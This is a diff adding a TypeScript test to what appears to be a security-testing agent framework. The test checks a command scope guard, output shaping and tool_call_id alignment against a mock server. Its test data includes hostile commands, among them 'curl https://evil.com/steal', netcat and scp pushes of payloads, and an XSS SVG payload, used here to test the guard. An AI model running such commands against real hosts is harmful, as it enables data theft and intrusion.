@@ -36,7 +36,10 @@ import {
   isPeerWorkerWritePath,
 } from "../src/kernel/scope_policy.js";
 import envAndScopeGuard from "../src/pi-extensions/env-and-scope-guard.js";
-import { analyzeShellSleepCommand, SleepPollingTracker } from "../src/pi-extensions/output-and-pacing.js";
+import { analyzeShellSleepCommand, shapeToolOutput, SleepPollingTracker } from "../src/pi-extensions/output-and-pacing.js";
+import { ChallengeStateStore } from "../src/kernel/state_store.js";
+import { runSparseCritic } from "../src/strategy/critic.js";
+import { runReasoner } from "../src/strategy/reasoner.js";
 import {
   checkCommandScope as checkCommandScopeViaFacade,
   sanitizeBoardWrite as sanitizeBoardWriteViaFacade,
@@ -1157,5 +1160,158 @@ test("evidence_gate regression: verifies workers/<author>/ artifacts and domain-
     assert.equal(vagueClaim.downgraded, true, "Vague hand-wavy claim without concrete proof must remain downgraded");
   } finally {
     fs.rmSync(chDir, { recursive: true, force: true });
+  }
+});
+
+test("Batch 1 hardening: zero false-positive ScopeGuard on jq/CORS/numeric-ID/hex/offline-scripts, non-HTML read preservation, sleep scoping, and Reasoner/Critic tool_call_id alignment", async () => {
+  const missionCtx = {
+    proxyPort: 43210,
+    allowedHosts: ["app.example.com", "10.0.5.10:6443"],
+    environmentConstraints: { blockPublicInternet: false },
+  };
+  const mustAllowMission = [
+    "curl -s https://app.example.com/api | jq '.[0].id'",
+    "curl -s https://app.example.com/api/orders/123456789?ts=1735689600",
+    "gdb -batch -ex 'disas 0x401234' ./bin",
+    "python3 -c 'x = 0x41; print(x)'",
+    'curl -H "Origin: https://evil.com" -H "X-Forwarded-For: 10.0.0.1" https://app.example.com/api',
+    'curl -d \'<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>\' https://app.example.com/upload',
+    "curl -s 'https://app.example.com/redirect?next=https://evil.com'",
+    "curl -sk https://10.0.5.10:6443/version",
+    "grep -rn '192.168.1.1' ../../ro/nginx.conf | head -20",
+  ];
+  for (const cmd of mustAllowMission) {
+    const v = checkCommandScope(cmd, missionCtx);
+    assert.equal(v.forbidden, false, `Expected mission command allowed: ${cmd} (got: ${v.reason})`);
+  }
+  assert.equal(checkCommandScope("curl https://evil.com/steal", missionCtx).forbidden, true);
+  assert.equal(checkCommandScope("curl -sk https://10.0.5.11:6443/version", missionCtx).forbidden, true);
+  assert.equal(checkCommandScope("curl http://0x7f000001:43210/v1", missionCtx).forbidden, true);
+
+  const offlineCtx = {
+    proxyPort: 43210,
+    environmentConstraints: { blockPublicInternet: true },
+  };
+  for (const cmd of [
+    "scp exploit.sh user@10.0.1.5:/tmp/",
+    "nc 10.0.1.5 9999 < payload.so",
+    "python3 solve.py --host 10.0.1.5 run.sh",
+    "grep -rn 'https://github.com' ../../ro/ | head -10",
+  ]) {
+    const v = checkCommandScope(cmd, offlineCtx);
+    assert.equal(v.forbidden, false, `Expected offline command allowed: ${cmd} (got: ${v.reason})`);
+  }
+
+  // HTML skeletonizer must NEVER mangle read/grep source code or non-HTML JSON responses
+  const bigPy = Array.from({ length: 340 }, (_, i) =>
+    i === 120 ? 'def err(): return "<html><body><form>err</form></body></html>"' : `def fn_${i}(x: list[str]) -> int: return ${i}`,
+  ).join("\n");
+  const readShaped = shapeToolOutput("read", bigPy, "/tmp/step_read.log");
+  assert.doesNotMatch(readShaped.text, /output-governor shaped HTML/);
+  assert.ok(readShaped.text.includes("def fn_0(x: list[str])"), "read truncation must preserve real source code and angle brackets");
+
+  const bigJson = `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{"html":"<html><body>${"a".repeat(18_000)}</body></html>"}`;
+  const jsonShaped = shapeToolOutput("bash", bigJson, "/tmp/step_json.log");
+  assert.doesNotMatch(jsonShaped.text, /output-governor shaped HTML/);
+
+  // SleepPollingTracker: unrelated sleep after done must NOT be flagged as busy_wait_loop
+  const afterLoop = analyzeShellSleepCommand("while read h; do echo $h; done < hosts.txt; sleep 3");
+  assert.equal(afterLoop.busyWaitLoop, false);
+
+  // Reasoner & Critic: >6 / >4 parallel tool_calls in Round 1 must match tool_call_id 1:1 on Round 2 (zero HTTP 400 mismatch)
+  let roundSeen = 0;
+  let allIdsMatched = true;
+  let sawMissionGoalInPrompt = false;
+  const mockSrv = http.createServer((req, res) => {
+    const chunks: Buffer[] = [];
+    req.on("data", (c: Buffer) => chunks.push(c));
+    req.on("end", () => {
+      const body = JSON.parse(Buffer.concat(chunks).toString("utf-8")) as {
+        messages: Array<{ role: string; content?: string; tool_calls?: Array<{ id: string }>; tool_call_id?: string }>;
+      };
+      roundSeen += 1;
+      const userText = body.messages.filter((m) => m.role === "user").map((m) => m.content ?? "").join("\n");
+      if (userText.includes("Audit FastAPI auth endpoints")) sawMissionGoalInPrompt = true;
+
+      const assistantWithTools = body.messages.find((m) => m.role === "assistant" && Array.isArray(m.tool_calls));
+      if (assistantWithTools) {
+        const expectedIds = new Set((assistantWithTools.tool_calls ?? []).map((t) => t.id));
+        const actualIds = new Set(body.messages.filter((m) => m.role === "tool").map((m) => m.tool_call_id ?? ""));
+        if (expectedIds.size !== actualIds.size || [...expectedIds].some((id) => !actualIds.has(id))) {
+          allIdsMatched = false;
+          res.writeHead(400, { "content-type": "application/json" });
+          res.end(JSON.stringify({ error: "missing tool_call_id" }));
+          return;
+        }
+        res.writeHead(200, { "content-type": "application/json" });
+        const isCritic = req.headers["x-fruit-worker-id"] === "critic";
+        res.end(
+          JSON.stringify({
+            choices: [
+              {
+                message: {
+                  role: "assistant",
+                  content: isCritic
+                    ? JSON.stringify({ verdict: "on_track", hidden_assumptions: [], exhausted_paths: [], orthogonal_hypotheses: [], dispatch_hint: "" })
+                    : JSON.stringify({ progress_verdict: "narrowing", action: "continue", investment: "focus", intents: [], rationale: "ok" }),
+                },
+              },
+            ],
+          }),
+        );
+        return;
+      }
+
+      // Round 1: emit 8 parallel tool_calls (exceeds both Reasoner cap=6 and Critic cap=4)
+      res.writeHead(200, { "content-type": "application/json" });
+      res.end(
+        JSON.stringify({
+          choices: [
+            {
+              message: {
+                role: "assistant",
+                content: null,
+                tool_calls: Array.from({ length: 8 }, (_, idx) => ({
+                  id: `tc_${idx}`,
+                  type: "function",
+                  function: { name: "list_dir", arguments: JSON.stringify({ path: "." }) },
+                })),
+              },
+            },
+          ],
+        }),
+      );
+    });
+  });
+  await new Promise<void>((r) => mockSrv.listen(0, "127.0.0.1", () => r()));
+  const srvPort = (mockSrv.address() as AddressInfo).port;
+  const tmpCh = makeTempDir("fruit-b1-judge-");
+  try {
+    const ch = {
+      unique_code: "mission-open",
+      name: "FastAPI Audit",
+      description: "Audit FastAPI auth endpoints",
+      flag_count: 0,
+      correct_flag_count: 0,
+      is_completed: false,
+    };
+    const store = new ChallengeStateStore(tmpCh, ch);
+    const rDecision = await runReasoner(ch, store, { proxyPort: srvPort, modelId: "test", hasUnstartedChallenges: false });
+    assert.equal(rDecision.action, "continue");
+    assert.equal(sawMissionGoalInPrompt, true, "Open-assessment Reasoner must receive real Mission Goal");
+
+    const cRes = await runSparseCritic(
+      ch,
+      store,
+      { ready: true, domain: "general", briefing: "FastAPI repo", downloadedFiles: [] },
+      { trigger: "stagnation", pass: 1 },
+      { proxyPort: srvPort, modelId: "test", timeoutMs: 10_000 },
+    );
+    assert.equal(cRes.ok, true);
+    assert.equal(allIdsMatched, true, "Reasoner & Critic must slice assistantMsg.tool_calls before emitting tool replies");
+    assert.ok(roundSeen >= 4);
+  } finally {
+    await new Promise<void>((r) => mockSrv.close(() => r()));
+    fs.rmSync(tmpCh, { recursive: true, force: true });
   }
 });
